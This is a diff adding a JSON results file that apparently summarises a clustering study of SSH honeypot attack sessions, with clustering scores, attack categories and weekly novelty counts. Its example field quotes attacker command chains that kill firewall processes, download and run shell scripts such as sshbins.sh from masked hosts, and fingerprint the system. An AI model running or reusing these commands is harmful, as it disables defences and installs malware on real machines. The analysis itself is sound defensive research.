@@ -1,0 +1,378 @@
+{
+ "sessions": 77984,
+ "train_sessions": 54588,
+ "test_sessions": 23396,
+ "period": [
+  "2026-02-17",
+  "2026-03-31"
+ ],
+ "cut_day": "2026-02-27",
+ "ips": 4873,
+ "behavior_families": 306,
+ "word_families": 305,
+ "train_word_families": 70,
+ "vocabulary": 225,
+ "best_k": 19,
+ "kmeans": {
+  "19": {
+   "silhouette": 0.285,
+   "ari_families": 0.228,
+   "ari_sessions": 0.948,
+   "homogeneity": 0.777,
+   "completeness": 0.452,
+   "clusters_over_90pct_family_purity": 13
+  },
+  "6": {
+   "silhouette": 0.177,
+   "ari_families": 0.328,
+   "ari_sessions": 0.95,
+   "homogeneity": 0.583,
+   "completeness": 0.525,
+   "clusters_over_90pct_family_purity": 2
+  }
+ },
+ "k_selection": [
+  {
+   "k": 2,
+   "silhouette": 0.1209,
+   "ari_families": 0.2828
+  },
+  {
+   "k": 3,
+   "silhouette": 0.1432,
+   "ari_families": 0.5752
+  },
+  {
+   "k": 4,
+   "silhouette": 0.1532,
+   "ari_families": 0.2567
+  },
+  {
+   "k": 5,
+   "silhouette": 0.1758,
+   "ari_families": 0.4147
+  },
+  {
+   "k": 6,
+   "silhouette": 0.1773,
+   "ari_families": 0.3283
+  },
+  {
+   "k": 7,
+   "silhouette": 0.193,
+   "ari_families": 0.4189
+  },
+  {
+   "k": 8,
+   "silhouette": 0.1967,
+   "ari_families": 0.3066
+  },
+  {
+   "k": 9,
+   "silhouette": 0.2055,
+   "ari_families": 0.2639
+  },
+  {
+   "k": 10,
+   "silhouette": 0.2032,
+   "ari_families": 0.2468
+  },
+  {
+   "k": 11,
+   "silhouette": 0.1713,
+   "ari_families": 0.2052
+  },
+  {
+   "k": 12,
+   "silhouette": 0.1919,
+   "ari_families": 0.1969
+  },
+  {
+   "k": 13,
+   "silhouette": 0.1653,
+   "ari_families": 0.1732
+  },
+  {
+   "k": 14,
+   "silhouette": 0.2354,
+   "ari_families": 0.2371
+  },
+  {
+   "k": 15,
+   "silhouette": 0.1968,
+   "ari_families": 0.1584
+  },
+  {
+   "k": 16,
+   "silhouette": 0.2071,
+   "ari_families": 0.1585
+  },
+  {
+   "k": 17,
+   "silhouette": 0.202,
+   "ari_families": 0.1776
+  },
+  {
+   "k": 18,
+   "silhouette": 0.2082,
+   "ari_families": 0.1687
+  },
+  {
+   "k": 19,
+   "silhouette": 0.2852,
+   "ari_families": 0.2283
+  },
+  {
+   "k": 20,
+   "silhouette": 0.238,
+   "ari_families": 0.1724
+  },
+  {
+   "k": 21,
+   "silhouette": 0.2373,
+   "ari_families": 0.1843
+  },
+  {
+   "k": 22,
+   "silhouette": 0.2596,
+   "ari_families": 0.1244
+  },
+  {
+   "k": 23,
+   "silhouette": 0.2847,
+   "ari_families": 0.1238
+  }
+ ],
+ "dbscan": [
+  {
+   "eps": 0.2,
+   "clusters": 1,
+   "noise_families": 58,
+   "noise_sessions": 46973,
+   "ari": 0.0
+  },
+  {
+   "eps": 0.3,
+   "clusters": 1,
+   "noise_families": 57,
+   "noise_sessions": 46971,
+   "ari": 0.0
+  },
+  {
+   "eps": 0.4,
+   "clusters": 1,
+   "noise_families": 55,
+   "noise_sessions": 46969,
+   "ari": 0.0
+  },
+  {
+   "eps": 0.5,
+   "clusters": 2,
+   "noise_families": 51,
+   "noise_sessions": 46929,
+   "ari": 0.529
+  }
+ ],
+ "categories": {
+  "Targeted device and data search": 76,
+  "Full takeover chain": 818,
+  "SSH key backdoor": 12235,
+  "Malware download or execution": 404,
+  "Login check (echo probe)": 39798,
+  "System reconnaissance": 24616,
+  "Other / not covered": 37
+ },
+ "novelty": {
+  "known behavior": {
+   "sessions": 22937,
+   "families": 34,
+   "ips": 3415
+  },
+  "new mix of known words": {
+   "sessions": 219,
+   "families": 146,
+   "ips": 8
+  },
+  "variant of known behavior": {
+   "sessions": 72,
+   "families": 49,
+   "ips": 14
+  },
+  "really new": {
+   "sessions": 168,
+   "families": 40,
+   "ips": 9
+  }
+ },
+ "really_new_examples": [
+  {
+   "sessions": 67,
+   "ips": 3,
+   "first_seen": "2026-03-11",
+   "category": "Malware download or execution",
+   "similarity": 0.42,
+   "example": "pkill iptables -<N> ; pkill firewalld -<N> ; cd /tmp || cd /var/run || cd /mnt || cd /root || cd / ; <DL> sshbins.sh <URL> <DL> <URL> <CHMOD_X> sshbins.sh ; sh sshbins.sh ; <DL> <IP> -c get tftp1.sh ; <CHMOD_X> tftp1.sh ; sh tftp1.sh ; <DL> tftp2.sh -g <IP> ; <CHMOD_X> tftp2.sh ; sh tftp2.sh ; <DL> "
+  },
+  {
+   "sessions": 25,
+   "ips": 1,
+   "first_seen": "2026-03-08",
+   "category": "Malware download or execution",
+   "similarity": 0.44,
+   "example": "pkill iptables -<N> ; pkillfirewalld -<N> ; cd /tmp || cd /var/run || cd /mnt || cd /root || cd / ; ; <DL> <URL> <CHMOD_X> bins.sh ; ; sh bins.sh ; ; <DL> <IP> -c get tftp1.sh ; ; <CHMOD_X> tftp1.sh ; ; sh tftp1.sh ; ; <DL> tftp2.sh -g <IP> ; ; <CHMOD_X> tftp2.sh ; ; sh tftp2.sh ; ; <DL> anonymous -"
+  },
+  {
+   "sessions": 22,
+   "ips": 1,
+   "first_seen": "2026-03-09",
+   "category": "Malware download or execution",
+   "similarity": 0.41,
+   "example": "echo Tux:) ; pkill iptables -<N> ; pkillfirewalld -<N> ; cd /tmp || cd /var/run || cd /mnt || cd /root || cd / ; ; <DL> sshbins.shhttp://<IP>/sshbins.sh ; ; <DL> <URL> <CHMOD_X> sshbins.sh ; ; sh sshbins.sh ; ; <DL> <IP> -c get tftp1.sh ; ; <CHMOD_X> tftp1.sh ; ; sh tftp1.sh ; ; <DL> tftp2.sh -g <IP"
+  },
+  {
+   "sessions": 9,
+   "ips": 1,
+   "first_seen": "2026-03-02",
+   "category": "Login check (echo probe)",
+   "similarity": 0.36,
+   "example": "echo OKTEST123"
+  },
+  {
+   "sessions": 5,
+   "ips": 1,
+   "first_seen": "2026-03-24",
+   "category": "Malware download or execution",
+   "similarity": 0.36,
+   "example": "pkill iptables -<N> ; pkill firewalld -<N> ; <DL> sshbins.sh <URL> <DL> <URL> <CHMOD_X> sshbins.sh ; sh sshbins.sh ; <DL> <IP> -c get tftp1.sh ; <CHMOD_X> tftp1.sh ; sh tftp1.sh ; <DL> tftp2.sh -g <IP> ; <CHMOD_X> tftp2.sh ; sh tftp2.sh ; <DL> anonymous -p anonymous -P <N> <IP> ftp1.sh ftp1.sh ; sh "
+  },
+  {
+   "sessions": 4,
+   "ips": 2,
+   "first_seen": "2026-03-03",
+   "category": "System reconnaissance",
+   "similarity": 0.46,
+   "example": "uname -a ; cat /proc/cpuinfo ; free -m ; dmidecode|grep Vendor|head -n <N> ; dmidecode ; ps -x ; dmesg | grep irtual ; lspci | grep irti"
+  },
+  {
+   "sessions": 3,
+   "ips": 1,
+   "first_seen": "2026-03-08",
+   "category": "Malware download or execution",
+   "similarity": 0.47,
+   "example": "cd /tmp || cd /var/run || cd /mnt || cd /root || cd / ; ; <DL> <URL> <CHMOD_X> bins.sh ; ; sh bins.sh ; ; <DL> <IP> -c get tftp1.sh ; ; <CHMOD_X> tftp1.sh ; ; sh tftp1.sh ; ; <DL> tftp2.sh -g <IP> ; ; <CHMOD_X> tftp2.sh ; ; sh tftp2.sh ; ; <DL> anonymous -p anonymous -P <N> <IP> ftp1.sh ftp1.sh ; ; "
+  },
+  {
+   "sessions": 1,
+   "ips": 1,
+   "first_seen": "2026-03-02",
+   "category": "System reconnaissance",
+   "similarity": 0.48,
+   "example": "grep 'model name' /proc/cpuinfo <N>>/dev/null | head -<N> ; last -n <N> <N>>/dev/null | head -<N> ; cat /etc/issue <N>>/dev/null ; ls -la / ; pwd ; cat /proc/version <N>>/dev/null ; cat /etc/os-release <N>>/dev/null | head -<N> ; ls /var/log <N>>/dev/null | wc -l"
+  },
+  {
+   "sessions": 1,
+   "ips": 1,
+   "first_seen": "2026-03-02",
+   "category": "System reconnaissance",
+   "similarity": 0.49,
+   "example": "last -n <N> <N>>/dev/null | head -<N> ; crontab -l <N>>/dev/null | head -<N> ; pwd ; uptime ; mount | head -<N> ; ls /dev | wc -l ; ls -la / ; ps aux | head -<N>"
+  },
+  {
+   "sessions": 1,
+   "ips": 1,
+   "first_seen": "2026-03-02",
+   "category": "System reconnaissance",
+   "similarity": 0.49,
+   "example": "pwd ; ls -la / ; ps aux | head -<N> ; whoami ; cat /etc/os-release <N>>/dev/null | head -<N> ; cat /etc/issue <N>>/dev/null ; hostname ; last -n <N> <N>>/dev/null | head -<N>"
+  }
+ ],
+ "weekly": [
+  {
+   "week": "2026-02-16",
+   "new_families": 60,
+   "their_sessions": 64751,
+   "all_sessions": 48305
+  },
+  {
+   "week": "2026-02-23",
+   "new_families": 101,
+   "their_sessions": 12869,
+   "all_sessions": 11472
+  },
+  {
+   "week": "2026-03-02",
+   "new_families": 130,
+   "their_sessions": 235,
+   "all_sessions": 6041
+  },
+  {
+   "week": "2026-03-09",
+   "new_families": 7,
+   "their_sessions": 95,
+   "all_sessions": 6362
+  },
+  {
+   "week": "2026-03-16",
+   "new_families": 4,
+   "their_sessions": 26,
+   "all_sessions": 4381
+  },
+  {
+   "week": "2026-03-23",
+   "new_families": 1,
+   "their_sessions": 5,
+   "all_sessions": 1107
+  },
+  {
+   "week": "2026-03-30",
+   "new_families": 2,
+   "their_sessions": 3,
+   "all_sessions": 316
+  }
+ ],
+ "weekly_test": [
+  {
+   "week": "2026-02-23",
+   "known behavior": 5094,
+   "new mix of known words": 68,
+   "variant of known behavior": 14,
+   "really new": 13
+  },
+  {
+   "week": "2026-03-02",
+   "known behavior": 5881,
+   "new mix of known words": 85,
+   "variant of known behavior": 29,
+   "really new": 46
+  },
+  {
+   "week": "2026-03-09",
+   "known behavior": 6249,
+   "new mix of known words": 31,
+   "variant of known behavior": 2,
+   "really new": 80
+  },
+  {
+   "week": "2026-03-16",
+   "known behavior": 4335,
+   "new mix of known words": 0,
+   "variant of known behavior": 22,
+   "really new": 24
+  },
+  {
+   "week": "2026-03-23",
+   "known behavior": 1065,
+   "new mix of known words": 33,
+   "variant of known behavior": 4,
+   "really new": 5
+  },
+  {
+   "week": "2026-03-30",
+   "known behavior": 313,
+   "new mix of known words": 2,
+   "variant of known behavior": 1,
+   "really new": 0
+  }
+ ],
+ "test_category_other": 13
+}
